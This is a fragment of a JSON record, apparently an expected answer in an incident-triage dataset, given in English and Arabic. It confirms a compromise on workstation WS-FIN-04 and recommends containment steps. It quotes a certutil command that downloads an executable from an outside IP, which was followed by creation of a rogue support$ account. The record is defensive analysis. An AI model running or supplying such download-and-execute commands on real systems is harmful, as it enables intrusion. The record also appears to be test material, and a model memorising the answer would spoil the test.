+  "verdict": "Confirmed. On WS-FIN-04 (l.hassan) at day 2 10:06 cmd ran certutil -urlcache -split -f http://203.0.113.94/t.txt C:\\Users\\Public\\t.exe (212 KB, user agent 'CertUtil URL Agent'); t.exe ran a minute later and the local account support$ was created at 10:10. y.salem's certutil -hashfile on WS-IT-02 is a normal checksum. Isolate WS-FIN-04, delete support$, block 203.0.113.94, and add a rule for certutil with urlcache.",
+  "ar": "certutil نزّل ملف من 203.0.113.94 على WS-FIN-04، اشتغل، واتعمل حساب support$. استخدام -hashfile على WS-IT-02 طبيعي."
+ }
+]
